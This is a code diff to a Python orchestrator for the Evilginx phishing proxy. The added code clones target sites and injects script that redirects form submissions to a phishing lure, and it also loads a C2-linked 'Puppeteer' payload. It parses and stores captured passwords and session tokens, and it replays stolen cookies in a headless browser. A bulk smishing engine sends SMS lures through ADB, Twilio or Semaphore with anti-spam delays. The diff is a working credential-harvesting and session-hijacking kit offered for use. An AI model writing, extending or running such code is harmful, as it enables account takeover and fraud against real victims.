@@ -17,6 +17,7 @@ import argparse
 
 import os
 import sys
+import signal
 import subprocess
 import threading
 import time
@@ -96,10 +97,18 @@ landing_path:
             # Add prefix to avoid collisions with built-in phishlets (e.g. 'ph')
             # Use HYPHENS instead of underscores because Evilginx regex [a-zA-Z0-9\-\.]* ignores underscores.
             name = "ap-" + domain.replace(".", "-")
+            # LATE BINDING: Use {phish_domain} placeholder for the orchestrator to fill
             yaml_content = self.template_content.replace("{name}", name)\
                                                 .replace("{domain}", domain)\
                                                 .replace("{subdomain}", subdomain)\
-                                                .replace("{phish_domain}", "{phish_domain}") # Leave placeholder for late binding
+                                                .replace("{phish_domain}", "{phish_domain}")
+            
+            # OAuth/OIDC Tweak: 
+            # If the target URL has query params, we likely want the landing_path to be the actual path
+            # and the unauth_url to be the base.
+            p = urlparse(target_url)
+            landing_path = p.path if p.path else "/"
+            yaml_content = yaml_content.replace('path: "/"', f'path: "{landing_path}"')
 
             output_path = output_dir / f"{name}.yaml"
             
@@ -120,6 +129,208 @@ landing_path:
             print(f"[-] Phishlet Gen Error: {e}", flush=True)
             return None, None
 
+
+class CloningEngine:
+    """Automates static site cloning with JavaScript injection for Proxy redirection"""
+    def __init__(self, output_dir=None):
+        self.output_dir = output_dir or (ROOT_DIR / "clones")
+        self.output_dir.mkdir(parents=True, exist_ok=True)
+
+    def clone(self, target_url, phish_url):
+        """
+        Clones a site and redirects POST forms to the phish_url.
+        Returns the path to the index.html
+        """
+        print(f"[*] 🎨 Cloning target: {target_url}...", flush=True)
+        from urllib.parse import urlparse
+        p = urlparse(target_url)
+        domain_folder = p.netloc.replace(".", "_")
+        target_dir = self.output_dir / domain_folder
+
+        import shutil
+        # New Puppeteer Cloner
+        cloner_script = ROOT_DIR / "src" / "web" / "client" / "cloner.js"
+        
+        if not os.path.exists(cloner_script):
+            print("[-] Warning: cloner.js not found. Static cloning skipped.", flush=True)
+            return None
+
+        try:
+            # Run node cloner.js
+            # node cloner.js --url <url> --out <dir>
+            cmd = ["node", str(cloner_script), "--url", target_url, "--out", str(target_dir)]
+            print(f"[DEBUG] Cloning command: {cmd}", flush=True)
+            subprocess.run(cmd, check=False)
+            
+            # Find the index file
+            index_file = target_dir / "index.html"
+            if not index_file.exists():
+                print(f"[-] Clone failed to produce index.html in {target_dir}", flush=True)
+                # Try common alternates
+                alternates = list(target_dir.glob("*.html"))
+                if alternates: index_file = alternates[0]
+                else: return None
+
+            # INJECT REDIRECTION SCRIPT
+            # This script intercepts form submits and sends them to our Evilginx lure
+            injection = f"""
+            <script>
+            document.addEventListener('submit', function(e) {{
+                e.preventDefault();
+                let form = e.target;
+                let formData = new FormData(form);
+                let params = new URLSearchParams(formData).toString();
+                // Redirect to lure with captured data or just drop them at the proxy landing
+                window.location.href = "{phish_url}?" + params;
+            }}, true);
+            
+            // Also rewrite all internal links to land on the proxy if needed
+            // (Optional, but helps with the illusion)
+            </script>
+            """
+            
+            # --- PUPPETEER INJECTION ---
+            chat_loader_src = ROOT_DIR / "src" / "web" / "client" / "public" / "chat_loader.js"
+            if chat_loader_src.exists():
+                import shutil
+                chat_loader_dst = target_dir / "chat_loader.js"
+                shutil.copy(chat_loader_src, chat_loader_dst)
+                
+                # Determine C2 URL (Try to infer from env or default)
+                # In real scenario, this should be the public URL of the dashboard
+                c2_url = os.environ.get("PUPPETEER_C2", "http://localhost:5000") 
+                
+                injection += f"""
+                <script>window.PUPPETEER_C2 = "{c2_url}";</script>
+                <script src="chat_loader.js"></script>
+                """
+                print(f"[+] 🎭 Puppeteer Payload Injected.", flush=True)
+            # ---------------------------
+
+            with open(index_file, 'r') as f:
+                content = f.read()
+            
+            if "</body>" in content:
+                content = content.replace("</body>", injection + "</body>")
+            else:
+                content += injection
+
+            with open(index_file, 'w') as f:
+                f.write(content)
+                
+            print(f"[+] Static clone prepared: {index_file}", flush=True)
+            return index_file
+        except Exception as e:
+            print(f"[-] Cloning Error: {e}", flush=True)
+            return None
+
+
+
+class SmishingGod:
+    """
+    Advanced Smishing Engine.
+    Modes:
+    1. ADB (Zero-Cost): Uses connected Android phone via USB/WiFi.
+    2. API (Scale): Uses Twilio or generic HTTP gateway.
+    """
+    def __init__(self, mode="adb", api_config=None):
+        self.mode = mode
+        self.api_config = api_config or {}
+
+    def send_sms(self, phone_number, message):
+        if self.mode == "adb":
+            return self._send_adb(phone_number, message)
+        elif self.mode == "twilio":
+            return self._send_twilio(phone_number, message)
+        elif self.mode == "semaphore":
+            return self._send_semaphore(phone_number, message)
+        return False
+
+    def _send_adb(self, phone, msg):
+        try:
+            print(f"[*] 📱 ADB: Sending to {phone}...", flush=True)
+            import shlex
+            safe_msg = shlex.quote(msg)
+            cmd = f"adb shell am start -a android.intent.action.SENDTO -d sms:{phone} --es sms_body {safe_msg}"
+            subprocess.run(cmd, shell=True, stdout=subprocess.DEVNULL)
+            time.sleep(1.5)
+            # Try keyevent for "Send" (KEYCODE_ENTER=66 or TAB=61 + ENTER)
+            # This is heuristic and may fail on some screens.
+            subprocess.run("adb shell input keyevent 66", shell=True) # Enter
+            print(f"[+] 📨 SMS Sent (ADB) to {phone}", flush=True)
+            return True
+        except Exception as e:
+            print(f"[-] ADB Error: {e}", flush=True)
+            return False
+
+    def _send_twilio(self, phone, msg):
+        try:
+            print(f"[*] � Twilio: Sending to {phone}...", flush=True)
+            sid = self.api_config.get('sid')
+            token = self.api_config.get('token')
+            sender = self.api_config.get('sender')
+            
+            if not sid or not token:
+                print("[-] Twilio credentials missing.", flush=True)
+                return False
+
+            import requests
+            url = f"https://api.twilio.com/2010-04-01/Accounts/{sid}/Messages.json"
+            data = {'From': sender, 'To': phone, 'Body': msg}
+            
+            resp = requests.post(url, data=data, auth=(sid, token))
+            if resp.status_code in [200, 201]:
+                print(f"[+] 📨 SMS Sent (Twilio) to {phone}", flush=True)
+                return True
+            else:
+                print(f"[-] Twilio Fail {resp.status_code}: {resp.text}", flush=True)
+                return False
+        except Exception as e:
+            print(f"[-] Twilio Error: {e}", flush=True)
+            return False
+
+    def _send_semaphore(self, phone, msg):
+        try:
+            print(f"[*] 🔵 Semaphore: Sending to {phone}...", flush=True)
+            apikey = self.api_config.get('apikey')
+            sender = self.api_config.get('sender') or 'SEMAPHORE'
+            
+            if not apikey:
+                print("[-] Semaphore API Key missing.", flush=True)
+                return False
+
+            import requests
+            url = "https://api.semaphore.co/api/v4/messages"
+            data = {'apikey': apikey, 'number': phone, 'message': msg, 'sendername': sender}
+            
+            resp = requests.post(url, data=data)
+            if resp.status_code == 200:
+                 print(f"[+] 📨 SMS Sent (Semaphore) to {phone}", flush=True)
+                 return True
+            else:
+                 print(f"[-] Semaphore Fail {resp.status_code}: {resp.text}", flush=True)
+                 return False
+        except Exception as e:
+            print(f"[-] Semaphore Error: {e}", flush=True)
+            return False
+
+    def broadcast(self, numbers, message_template):
+        print(f"[*] 🚀 Starting Smishing Broadcast to {len(numbers)} targets...", flush=True)
+        count = 0
+        for num in numbers:
+            # Personalize if needed
+            final_msg = message_template.replace("{phone}", num)
+            
+            if self.send_sms(num, final_msg):
+                count += 1
+                print(f"[+] Broadcast Progress: {count}/{len(numbers)}", flush=True)
+            
+            # Anti-Spam Delay
+            import random
+            delay = random.uniform(2, 6)
+            time.sleep(delay)
+        
+        print(f"[+] Broadcast Complete. Sent {count} messages.", flush=True)
 
 
 class TunnelManager:
@@ -266,20 +477,25 @@ class EvilginxDriver:
         self.phishlets_dir = phishlets_dir
         self.process = None
         self.creds_file = BINARY_PATH.parent / "log" / "captured_creds.json"
+        self.last_lure_url = None
         
         # Ensure log dir exists
         self.creds_file.parent.mkdir(exist_ok=True)
 
-    def start(self):
+    def start(self, clean_start=False, developer_mode=False):
         # Use a local configuration directory to avoid conflicts with global ~/.evilginx
         config_dir = self.binary_path.parent.parent / "config"
-        # CLEANUP: Wipe config dir to avoid stale phishlets/collisions
-        if config_dir.exists():
+        # CLEANUP: Wipe config dir only if clean_start is True
+        if clean_start and config_dir.exists():
+            print("[*] 🧹 Cleaning up Evilginx configuration directory...", flush=True)
             import shutil
             shutil.rmtree(config_dir, ignore_errors=True)
         config_dir.mkdir(exist_ok=True, parents=True)
         
         cmd = [str(self.binary_path), "-p", str(self.phishlets_dir), "-c", str(config_dir)]
+        if developer_mode:
+            cmd.append("-developer")
+            print("[*] 🛠️  Evilginx DEVELOPER MODE enabled (auto self-signed certs)", flush=True)
         self.process = subprocess.Popen(
             cmd,
             stdin=subprocess.PIPE,
@@ -312,11 +528,23 @@ class EvilginxDriver:
             
             elif "intercepted session token" in clean_line:
                  self._save_session(clean_line)
+            
+            # 3. Capture Lure URL
+            # Example: https://dissectx.local/JEUNgrUD
+            if clean_line.startswith("https://") or clean_line.startswith("http://"):
+                if "/" in clean_line[8:]: # Must have a path
+                    self.last_lure_url = clean_line
+                    print(f"[*] 🚩 Detected Lure Path: {clean_line}", flush=True)
 
     def _save_credential(self, log_line):
         import json
         try:
-            # Simple heuristic parsing (robust regex would be better)
+            # Extract phishlet name from [name]
+            phishlet_source = "unknown"
+            match = re.search(r"\[(ap-[^\]]+)\]", log_line)
+            if match:
+                phishlet_source = match.group(1)
+
             # Format: ... user: <u_val> | pass: <p_val> ...
             user_part = log_line.split("user:")[1].split("|")[0].strip()
             pass_part = log_line.split("pass:")[1].strip()
@@ -326,23 +554,86 @@ class EvilginxDriver:
                 "type": "credential",
                 "username": user_part,
                 "password": pass_part,
-                "source": "evilginx"
+                "source": phishlet_source
             }
             self._append_json(entry)
-            print(f"[+] 💰 CREDENTIAL CAPTURED: {user_part}", flush=True)
+            print(f"[+] 💰 CREDENTIAL CAPTURED ({phishlet_source}): {user_part}", flush=True)
         except:
             pass
 
     def _save_session(self, log_line):
         import json
+        phishlet_source = "unknown"
+        match = re.search(r"\[(ap-[^\]]+)\]", log_line)
+        if match:
+            phishlet_source = match.group(1)
+
+        # Parse the JSON from the log line if possible, often it's "all auth tokens intercept" followed by JSON dump
+        # But Evilginx2 logs format is tricky. Usually "Session tokens intercepted:" followed by the JSON structure.
+        # But `_stream_output` does "tokens:" detection.
+        # Let's assume log_line IS the JSON line or contains it.
+        # However, checking `_stream_output`, the line passed here is "tokens: { ..."
+        
+        # We need to extract the JSON part.
+        cookies_json_str = "{}"
+        try:
+             json_part = log_line.split("tokens:", 1)[1].strip()
+             cookies_json_str = json_part
+             # Validate if it's loadable
+             json.loads(cookies_json_str) 
+        except:
+             # If parsing fails, we can't trigger Ghost Rider accurately
+             pass
+
         entry = {
             "timestamp": datetime.now().isoformat(),
             "type": "session",
-            "data": "Session Token Intercepted (Check details)",
-            "source": "evilginx"
+            "data": "Session Token Intercepted",
+            "source": phishlet_source
         }
         self._append_json(entry)
-        print(f"[+] 🍪 SESSION CAPTURED", flush=True)
+        print(f"[+] 🍪 SESSION CAPTURED ({phishlet_source})", flush=True)
+        
+        # --- GHOST RIDER TRIGGER ---
+        # Fire and forget
+        def launch_ghost_rider():
+            try:
+                # Resolve script path
+                script_path = ROOT_DIR / "src" / "web" / "client" / "ghost_rider.js"
+                
+                # We need the target URL (lure). 
+                # Ideally, we should know the login URL.
+                # For now, let's try to infer or pass a "dashboard" url if known, or just the phish_url.
+                # But we don't have access to phish_url easily here inside `EvilginxDriver`.
+                # We can try to extract 'domain' from the cookies and assume 'https://<domain>'
+                
+                target_url = "https://www.google.com" # Fallback
+                try:
+                    c = json.loads(cookies_json_str)
+                    # Try to find a domain
+                    for d in c.keys():
+                        target_url = f"https://{d}"
+                        break
+                except: pass
+
+                # Output path
+                filename = f"session_{int(time.time())}.png"
+                out_path = ROOT_DIR / "src" / "web" / "client" / "public" / "captures" / filename
+                
+                # Exec
+                print(f"[*] 👻 Ghost Rider: Launching for {target_url}", flush=True)
+                subprocess.Popen([
+                    "node", str(script_path),
+                    "--url", target_url,
+                    "--cookies", cookies_json_str,
+                    "--output", str(out_path)
+                ], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+                
+            except Exception as e:
+                print(f"[-] Ghost Rider Launch Failed: {e}", flush=True)
+
+        threading.Thread(target=launch_ghost_rider, daemon=True).start()
+        # ---------------------------
 
     def _append_json(self, entry):
         import json
@@ -382,13 +673,15 @@ class SpidermanOrchestrator:
         # ... logic ...
         pass # (Assume implemented as before)
 
-    def auto_phish(self, target_url, custom_domain=None, is_vps=False):
+    def auto_phish(self, target_url, custom_domain=None, is_vps=False, is_local=False, clone=False):
         print(BANNER, flush=True)
         print(f"[*] 🎯 TARGET ACQUIRED: {target_url}", flush=True)
         if custom_domain:
             print(f"[*] 🌐 CUSTOM DOMAIN: {custom_domain}", flush=True)
         if is_vps:
             print("[*] ☁️ VPS MODE: ACTIVE", flush=True)
+        if is_local:
+            print("[*] 🏠 LOCAL MODE: ACTIVE", flush=True)
         print("[*] 🚀 Initializing Infrastructure in parallel...", flush=True)
         
         # Load Config
@@ -409,38 +702,77 @@ class SpidermanOrchestrator:
         except Exception as e:
             print(f"[-] Config Load Error: {e}", flush=True)
 
-        # --- PRE-FLIGHT CHECK: Free Port 80 ---
-        # Evilginx should bind to 80 now (tunnel forwards 80 -> public).
-        if os.geteuid() != 0:
-            print("[!] CRITICAL: Port 80 requires ROOT. Please run with sudo.", flush=True)
-        
+        # 1. Path Setup & Driver Init
+        abs_binary = BINARY_PATH
+        phishlets_dir = abs_binary.parent / "phishlets"
+        phishlets_dir.mkdir(parents=True, exist_ok=True)
+        self.driver = EvilginxDriver(abs_binary, phishlets_dir)
+
+        # Pre-flight port cleanup
         self._free_port(8080)
-        self._free_port(4300) # Clean up Pinggy Debugger port
+        self._free_port(4300)
 
         pinggy_token = config.get("pinggy_token", "")
         ngrok_token = config.get("ngrok_token", "")
         
-        # Determine if we need a tunnel
-        use_tunnel = not custom_domain and not is_vps
-        
-        if use_tunnel:
-            self.tunnel = TunnelManager(port=443, token=pinggy_token, ngrok_token=ngrok_token)
-            # Start tunnel in a daemon thread so it doesn't block cloning
-            tunnel_thread = threading.Thread(target=self.tunnel.start, daemon=True)
-            tunnel_thread.start()
-        else:
-            self.tunnel = None
-            print("[*] Bypassing tunnel (VPS/Custom Domain active)", flush=True)
-        
-        self._free_port(8080)
-        self._free_port(4300) # Clean up Pinggy Debugger port
-        if is_vps:
+        # 1. Mode Determination & Infrastructure Setup
+        fake_domain = "metrics-login.localhost"
+        external_ip = "127.0.0.1"
+        bind_ip = "0.0.0.0"
+        http_p = "8080"
+        https_p = "8081"
+        autocert = "off"
+        use_tunnel = False
+
+        if is_local:
+            fake_domain = custom_domain if custom_domain else "dissectx.local"
+            print(f"[*] 🏠 Local Mode: Using {fake_domain}", flush=True)
+            self._manage_hosts_file(fake_domain, target_url)
+            http_p = "80"
+            https_p = "443"
+            autocert = "off" # developer mode handles this
+            
             self._free_port(80)
             self._free_port(443)
+        elif is_vps and custom_domain:
+            fake_domain = custom_domain
+            print(f"[*] ☁️ VPS Mode: Using Real Domain {fake_domain}", flush=True)
+            try:
+                import urllib.request
+                external_ip = urllib.request.urlopen('https://api.ipify.org', timeout=5).read().decode('utf8')
+                print(f"[+] Detected Public IP: {external_ip}", flush=True)
+            except:
+                print("[!] Could not detect public IP. Check internet connectivity.", flush=True)
+            http_p = "80"
+            https_p = "443"
+            autocert = "on"
+            self._free_port(80)
+            self._free_port(443)
+        else:
+            # Tunnel Mode (Default)
+            use_tunnel = True
+            print("[*] 🚇 Tunnel Mode: Initializing infrastructure...", flush=True)
+            self.tunnel = TunnelManager(port=443, token=pinggy_token, ngrok_token=ngrok_token)
+            self.tunnel.start() # Start synchronously to get URL before config
+            
+            # Wait for URL
+            for _ in range(15):
+                if self.tunnel.public_url: break
+                time.sleep(2)
+            
+            if self.tunnel.public_url:
+                from urllib.parse import urlparse
+                p = urlparse(self.tunnel.public_url)
+                fake_domain = p.netloc
+                print(f"[+] 🚇 Tunneled Domain Detected: {self.tunnel.public_url}", flush=True)
+            else:
+                print("[-] Warning: Tunnel URL detection timed out. Using fallback.", flush=True)
+            self._free_port(8080)
+
+        self._free_port(4300) # Clean up Pinggy Debugger port
         
         # 2. Phishlet Generation (SYNC)
-        phishlets_dir = BINARY_PATH.parent / "phishlets"
-        phishlets_dir.mkdir(parents=True, exist_ok=True)
+        # (phishlets_dir and abs_binary already defined above)
         
         pg = PhishletGenerator()
         phishlet_name, _ = pg.generate(target_url, phishlets_dir)
@@ -451,8 +783,6 @@ class SpidermanOrchestrator:
 
         # 2b. Cleanup ALL other phishlets to avoid collisions
         print("[*] 🧹 Cleaning up phishlets directory...", flush=True)
-        # Ensure binary path is defined before use in loop
-        abs_binary = Path("/Users/hades/Desktop/DissectX/evilginx2/build/evilginx")
         for pfile in phishlets_dir.glob("*.yaml"):
              if pfile.name != f"{phishlet_name}.yaml":
                   print(f"[*] Moving conflicting/extra phishlet: {pfile.name} to backup", flush=True)
@@ -470,20 +800,14 @@ class SpidermanOrchestrator:
 
         # 3. Launch & Configure (SYNC - BEFORE CLONE)
         print("[*] 🚀 Launching Evilginx Engine via Driver...", flush=True)
-        # Ensure we use the ABSOLUTE path to the newly built binary!
-        self.driver = EvilginxDriver(abs_binary, phishlets_dir)
-        self.driver.start()
+        # self.driver is already initialized!
+        self.driver.start(clean_start=True, developer_mode=is_local) # Enable developer mode for local SS
         
-        # 4. Background Clone (Don't block the proxy!)
-        goclone_path = self._get_tool_path("goclone")
-        if goclone_path:
-            def run_clone():
-                print(f"[+] Background Clone: {target_url}", flush=True)
-                try:
-                    subprocess.run([goclone_path, target_url], check=False, stdout=subprocess.DEVNULL, timeout=30)
-                    print("[+] Background Clone Complete.", flush=True)
-                except: pass
-            threading.Thread(target=run_clone, daemon=True).start()
+        # 4. Background Clone (Pro Feature)
+        if clone:
+             print("[*] 🛡️  Static Cloning Mode: Initializing...", flush=True)
+             # Note: We trigger this AFTER we have the real lure URL in the final section
+             pass
         
         # DEBUG: List loaded phishlets to verify (Fix for "not found" error)
         # Wait a brief moment for startup and tunnel negotiation
@@ -508,32 +832,6 @@ class SpidermanOrchestrator:
         else:
              print("[*] Skipping Tunnel wait (VPS/Domain Mode)", flush=True)
 
-        # Determine simulation domain
-        fake_domain = "metrics-login.localhost" 
-        external_ip = "127.0.0.1" 
-        bind_ip = "0.0.0.0"
-        http_p = "8080"
-        https_p = "8081"
-        autocert = "off"
-        
-        if use_tunnel and self.tunnel.public_url:
-            print(f"[+] 🚇 Tunneled Domain Detected: {self.tunnel.public_url}", flush=True)
-            fake_domain = self.tunnel.public_url.replace("https://", "").replace("http://", "").replace("/", "")
-            external_ip = "127.0.0.1"
-        elif custom_domain:
-            fake_domain = custom_domain
-            if is_vps:
-                print("[*] Fetching Public IP...", flush=True)
-                try:
-                    external_ip = requests.get("https://api.ipify.org").text
-                    print(f"[+] VPS IP: {external_ip}", flush=True)
-                except:
-                    print("[-] Failed to detect public IP, using 127.0.0.1", flush=True)
-                http_p = "80"
-                https_p = "443"
-                autocert = "on"
-            else:
-                external_ip = "127.0.0.1"
         # -----------------------------
         
         # Update phishlet with late-bound domain
@@ -549,13 +847,14 @@ class SpidermanOrchestrator:
             print(f"[-] Failed to update phishlet domain: {e}", flush=True)
 
         # Scripted Interaction
+        from urllib.parse import urlparse
         cmds = [
             f"config domain {fake_domain}",
             f"config ipv4 external {external_ip}",
             f"config ipv4 bind {bind_ip}", 
             f"config http_port {http_p}",
             f"config https_port {https_p}",
-            f"config unauth_url {target_url}", 
+            f"config unauth_url https://{urlparse(target_url).netloc}", # Use BASE domain for unauth to avoid breaking redirect loops
             f"config autocert {autocert}",
 
             f"phishlets hostname {phishlet_name} {fake_domain}",
@@ -573,65 +872,141 @@ class SpidermanOrchestrator:
         print("[*] Restarting Evilginx to apply port configuration...", flush=True)
         self.driver.stop()
         time.sleep(2)
-        self.driver.start()
+        self.driver.start(developer_mode=is_local)
         time.sleep(3)
             
         print("\n[+] 🕷️ SPIDERMAN OPERATION ACTIVE", flush=True)
         
+        # Wait for lure capture
+        time.sleep(1)
+        
         final_url = ""
-        if self.tunnel.public_url:
-             final_url = f"{self.tunnel.public_url}/" # Root is the landing path
+        if use_tunnel and self.tunnel and self.tunnel.public_url:
+             path = ""
+             if self.driver.last_lure_url:
+                 from urllib.parse import urlparse
+                 path = urlparse(self.driver.last_lure_url).path
+             
+             final_url = f"{self.tunnel.public_url}{path}" 
              print(f"[+] 🌍 PUBLIC PHISHING URL: {final_url}", flush=True)
-             print(f"[+] LURE_URL: {final_url}", flush=True) # Explicit for frontend parsing
+             print(f"[+] LURE_URL: {final_url}", flush=True) 
         else:
-             final_url = f"http://{fake_domain}/"
-             print(f"[+] Phishing Lure deployed (Local): {final_url}", flush=True)
+             proto = "https" if (autocert == "on" or is_local) else "http"
+             port_suffix = ""
+             # Add port suffix if not using standard 80/443
+             current_p = http_p if proto == "http" else https_p
+             if (proto == "http" and current_p != "80") or (proto == "https" and current_p != "443"):
+                 port_suffix = f":{current_p}"
+                 
+             path = ""
+             if self.driver.last_lure_url:
+                 from urllib.parse import urlparse
+                 path = urlparse(self.driver.last_lure_url).path
+
+             final_url = f"{proto}://{fake_domain}{port_suffix}{path}"
+             print(f"[+] Phishing Lure deployed ({'VPS' if is_vps else 'Local'}): {final_url}", flush=True)
              print(f"[+] LURE_URL: {final_url}", flush=True)
+
+        # 4b. Finalize Clone (if enabled)
+        if clone and final_url:
+            ce = CloningEngine()
+            clone_index = ce.clone(target_url, final_url)
+            if clone_index:
+                print(f"[+] 🎭 STEALTH CLONE READY: {clone_index}", flush=True)
+                print(f"[+] To use the clone, point victims to the local server or use it as a portal.", flush=True)
              
         print("[+] Telegram Sync: READY", flush=True)
         print("[+] Credential Harvester: ACTIVE (Parsing Logs)", flush=True)
 
         # 5. Local Bind Verification
-        print("[*] Verifying local bound port 8080...", flush=True)
-        try:
-            import socket
-            for _ in range(10):
-                with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
-                    if s.connect_ex(('127.0.0.1', 8080)) == 0:
-                        print("[+] SUCCESS: Evilginx is listening on 127.0.0.1:8080", flush=True)
-                        break
-                time.sleep(1)
-            else:
-                 print("[!] WARNING: Could not detect Evilginx on 8080. Check RAW logs.", flush=True)
-        except: pass
+        if is_local:
+            print(f"[*] Verifying local bound port {http_p}...", flush=True)
+            try:
+                import socket
+                for _ in range(10):
+                    with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+                        if s.connect_ex(('127.0.0.1', int(http_p))) == 0:
+                            print(f"[+] SUCCESS: Evilginx is listening on 127.0.0.1:{http_p}", flush=True)
+                            break
+                    time.sleep(1)
+                else:
+                     print(f"[!] WARNING: Could not detect Evilginx on {http_p}. Check RAW logs.", flush=True)
+            except: pass
+        else:
+            # Tunnel/VPS modes might not need local verification or might use different ports
+            pass
+
+        # 6. PERSISTENCE LOOP
+        print("[*] Entering Persistence Mode. Use Stop in Frontend or Ctrl-C here to exit.", flush=True)
         
-if __name__ == "__main__":
-    parser = argparse.ArgumentParser(description="Spiderman Mode - Evilginx Orchestrator")
-    parser.add_argument("-t", "--target", help="Target URL (cloning)", required=True)
-    parser.add_argument("-d", "--domain", help="Custom Domain (purchased)", default=None)
-    parser.add_argument("--vps", help="Active VPS Mode (direct IP binding)", action="store_true")
-    parser.add_argument("--telegram-token", help="Telegram Bot Token", default=None)
-    parser.add_argument("--chat-id", help="Telegram Chat ID", default=None)
-    
-    args = parser.parse_args()
+        # Setup signal handler for clean exit
+        def signal_handler(sig, frame):
+            print("\n[*] 🛑 Termination signal received. Cleaning up...", flush=True)
+            if self.driver:
+                self.driver.stop()
+            if self.tunnel:
+                self.tunnel.stop()
+            sys.exit(0)
+            
+        signal.signal(signal.SIGINT, signal_handler)
+        signal.signal(signal.SIGTERM, signal_handler)
 
-    orchestrator = SpidermanOrchestrator(
-        telegram_token=args.telegram_token,
-        chat_id=args.chat_id
-    )
-    
-    try:
-        orchestrator.auto_phish(
-            target_url=args.target,
-            custom_domain=args.domain,
-            is_vps=args.vps
-        )
-    except KeyboardInterrupt:
-        print("\n[*] Exiting...", flush=True)
-        sys.exit(0)
+        try:
+            while True:
+                if self.driver.process and self.driver.process.poll() is not None:
+                    print("[-] Evilginx process died unexpectedly. Exiting.", flush=True)
+                    break
+                time.sleep(5)
+        except KeyboardInterrupt:
+            signal_handler(None, None)
 
-
-
+    def _manage_hosts_file(self, domain, target_url):
+        """Prints guidance AND attempts to update /etc/hosts if running as root"""
+        from urllib.parse import urlparse
+        p = urlparse(target_url)
+        orig_host = p.netloc
+        
+        domains_to_add = [domain, f"www.{domain}"]
+        parts = orig_host.split('.')
+        if len(parts) > 2:
+            domains_to_add.append(f"{parts[0]}.{domain}")
+            
+        # Deduplicate domains set
+        domains_to_add = sorted(list(set(domains_to_add)))
+            
+        print("\n" + "="*50)
+        print("🛠️  HOSTS FILE SYNCHRONIZATION")
+        
+        if os.getuid() == 0:
+            print("[*] Detected ROOT privileges. Attempting automatic update...", flush=True)
+            try:
+                hosts_path = "/etc/hosts"
+                with open(hosts_path, 'r') as f:
+                    content = f.read()
+                
+                updated = False
+                with open(hosts_path, 'a') as f:
+                    for d in domains_to_add:
+                        if d not in content:
+                            f.write(f"\n127.0.0.1\t{d} # Added by HexStrike")
+                            print(f"[+] Added to {hosts_path}: {d}", flush=True)
+                            updated = True
+                
+                if not updated:
+                    print("[*] All domain entries already exist in /etc/hosts.", flush=True)
+                else:
+                    print("[+] /etc/hosts updated successfully.", flush=True)
+            except Exception as e:
+                print(f"[-] Error updating /etc/hosts: {e}", flush=True)
+        else:
+             print("[!] NOT RUNNING AS ROOT. Manual update required.")
+             
+        # Always print summary for user visibility
+        print("-"*50)
+        for d in domains_to_add:
+            print(f"127.0.0.1\t{d}")
+        print("-"*50)
+        print("="*50 + "\n")
 
     def _free_port(self, port):
         """Kills any process listening on specified port."""
@@ -671,7 +1046,7 @@ if __name__ == "__main__":
             
         return None
 
-    def launch(self):
+    def launch_interactive(self):
         """Manual interactive mode"""
         print(BANNER)
         # Check privileges
@@ -682,22 +1057,64 @@ if __name__ == "__main__":
         subprocess.run(cmd, cwd=str(BINARY_PATH.parent))
 
 def main():
-    import argparse
-    parser = argparse.ArgumentParser()
-    parser.add_argument('-t', '--target', help='Target URL for Auto-Phishing')
-    parser.add_argument('--telegram-token')
-    parser.add_argument('--chat-id')
+    parser = argparse.ArgumentParser(description="Spiderman Mode - Evilginx Orchestrator")
+    parser.add_argument("-t", "--target", help="Target URL (cloning)")
+    parser.add_argument("-d", "--domain", help="Custom Domain (purchased or local label)", default=None)
+    parser.add_argument("--vps", help="Active VPS Mode (direct IP binding)", action="store_true")
+    parser.add_argument("--local", help="Active Local Mode (uses /etc/hosts)", action="store_true")
+    parser.add_argument("--clone", help="Enable Static Site Cloning (Stealth Mode)", action="store_true")
+    parser.add_argument("--telegram-token", help="Telegram Bot Token", default=None)
+    parser.add_argument("--chat-id", help="Telegram Chat ID", default=None)
+    
+    # Smishing Args
+    parser.add_argument("--smish", help="Enable Smishing Mode", action="store_true")
+    parser.add_argument("--msg", help="SMS Message Template")
+    parser.add_argument("--numbers", help="Target numbers (comma separated)")
+    # Smishing API Args
+    parser.add_argument("--sms-mode", help="Provider: adb, twilio, semaphore", default="adb")
+    parser.add_argument("--sms-key", help="API Key / Token")
+    parser.add_argument("--sms-user", help="API Username / SID")
+    parser.add_argument("--sms-sender", help="Sender Name / ID")
+
     args = parser.parse_args()
 
     orchestrator = SpidermanOrchestrator(
         telegram_token=args.telegram_token or os.getenv("TELEGRAM_TOKEN"),
         chat_id=args.chat_id or os.getenv("TELEGRAM_CHAT_ID")
     )
+    
+    try:
+        # Priority 1: Smishing Campaign (Standalone or Combined)
+        if args.smish and args.msg and args.numbers:
+            print(BANNER)
+            
+            api_config = {
+                "apikey": args.sms_key,
+                "token": args.sms_key, # Unified key/token
+                "sid": args.sms_user,
+                "sender": args.sms_sender
+            }
+            
+            sg = SmishingGod(mode=args.sms_mode, api_config=api_config)
+            nums = args.numbers.split(",")
+            print(f"[*] 📱 Initializing Smishing Campaign ({args.sms_mode.upper()}) for {len(nums)} targets...")
+            sg.broadcast(nums, args.msg)
+            if not args.target:
+                return # Exit if only smishing
 
-    if args.target:
-        orchestrator.auto_phish(args.target)
-    else:
-        orchestrator.launch()
+        if args.target:
+            orchestrator.auto_phish(
+                target_url=args.target,
+                custom_domain=args.domain,
+                is_vps=args.vps,
+                is_local=args.local,
+                clone=args.clone
+            )
+        else:
+            orchestrator.launch_interactive()
+    except KeyboardInterrupt:
+        print("\n[*] Exiting...", flush=True)
+        sys.exit(0)
 
 if __name__ == "__main__":
     main()
